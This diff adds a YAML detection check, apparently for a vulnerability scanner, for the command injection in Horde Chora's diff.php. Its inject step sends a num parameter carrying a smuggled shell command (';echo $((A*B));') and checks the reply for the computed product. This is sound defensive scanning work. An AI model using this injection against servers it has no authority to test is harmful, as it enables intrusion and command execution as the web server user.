@@ -1,0 +1,151 @@
+# Horde Chora <= 1.2.1 — command injection through the num parameter of diff.php
+#
+# Chora builds a shell command for the context diff and puts the num parameter into it unchecked, so a ";"
+# in num runs a command as the web server user.
+#
+# Detection (QoD 75, intrusive: runs a command on the target): under /chora, /horde/chora and the web root,
+# cvs.php must list a repository file (a link /co.php/<path>?r=…, one folder level deep is followed). Then
+# diff.php<file>?r1=1.1&r2=1.1&ty=c&num=3;echo $((A*B)); is requested with two random numbers: the finding needs
+# the product A*B in the reply, which only a shell that evaluated the expression can produce (the request holds
+# the factors, never the product). Control: the same request with num=3 alone must not contain the product.
+# A repository without any file, or a Chora that is not exposed, gives no finding.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/chora_remote_code_execution.nasl (GPL-2.0-only).
+# Improvement over the NVT: a computed marker instead of reading a system file, and a plain-request control.
+uid: 5c2d7f64-39a1-4d58-b6e2-0a7f1c9e3b48
+name: "Horde Chora diff.php command injection"
+description: |
+  Detects the command injection in the diff.php script of Horde Chora 1.2.1 and earlier.
+
+  Under /chora, /horde/chora and the web root, the check finds a file of the repository through cvs.php, then asks
+  diff.php for a diff of that file with a num parameter that ends in a shell command printing the product of two
+  random numbers. The finding is reported when the product appears in the reply, while the same request without the
+  injected command does not contain it. The injected command only prints a number; the test is intrusive because it
+  runs a command on the server.
+cves: []
+severity: high
+cvss: 7.5
+category: rce
+confidence_base: 0.30
+tags: [horde, chora, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ a: rand_int(1000, 9999), b: rand_int(1000, 9999) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["/chora", "/horde/chora", ""]
+
+  - id: init-l0
+    action: set_var
+    var_name: l0
+    var_value: {status: 0, body: ""}
+
+  - id: init-l1
+    action: set_var
+    var_name: l1
+    var_value: {status: 0, body: ""}
+
+  - id: init-ex
+    action: set_var
+    var_name: ex
+    var_value: {status: 0, body: ""}
+
+  - id: init-ct
+    action: set_var
+    var_name: ct
+    var_value: {status: 0, body: ""}
+
+  - id: list0
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/cvs.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: l0
+
+  - id: pick0
+    action: script
+    store_as: pk
+    code: |
+      let b = if l0.status == 200 && type_of(l0.body) == "string" { l0.body } else { "" };
+      let f = eregmatch("/co\\.php(/[^\"'<>\\s?]+)\\?r=", b);
+      let d = eregmatch("folder\\.gif[^>]+>&nbsp;([A-Za-z0-9_.-]+)/</a>", b);
+      #{ file: if f.len() > 1 { f[1] } else { "" }, sub: if f.len() < 2 && d.len() > 1 { "/" + d[1] } else { "" } }
+
+  - id: list1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/cvs.php{{pk.sub}}"
+    condition: 'pk.sub != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: l1
+
+  - id: pick1
+    action: script
+    store_as: fl
+    code: |
+      let b = if l1.status == 200 && type_of(l1.body) == "string" { l1.body } else { "" };
+      let f = eregmatch("/co\\.php(/[^\"'<>\\s?]+)\\?r=", b);
+      if pk.file != "" { pk.file } else if f.len() > 1 && pk.sub != "" { f[1] } else { "" }
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/diff.php{{fl}}?r1=1.1&r2=1.1&ty=c&num=3;echo%20$(({{q.a}}*{{q.b}}));"
+    condition: 'fl != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ex
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/diff.php{{fl}}?r1=1.1&r2=1.1&ty=c&num=3"
+    condition: "ex.status > 0"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ct
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let m = "" + (q.a * q.b);
+      fl != "" && ex.status > 0 && ct.status > 0 && type_of(ex.body) == "string" && type_of(ct.body) == "string"
+        && ex.body.contains(m) && !ct.body.contains(m)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "Horde Chora diff.php command injection"
+        description: "Under {{dir}} on port {{port}}, diff.php of Horde Chora ran a shell command injected through the num parameter (the product of two random numbers came back), while the plain request did not contain it: anyone who can reach Chora can run commands as the web server user."
+        remediation: "Update Horde Chora to 1.2.2 or later, or remove it from internet-facing servers."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/diff.php{{fl}}?…num=3;echo $(({{q.a}}*{{q.b}})); returned the computed product on port {{port}}; the plain request did not"
+      stop: true
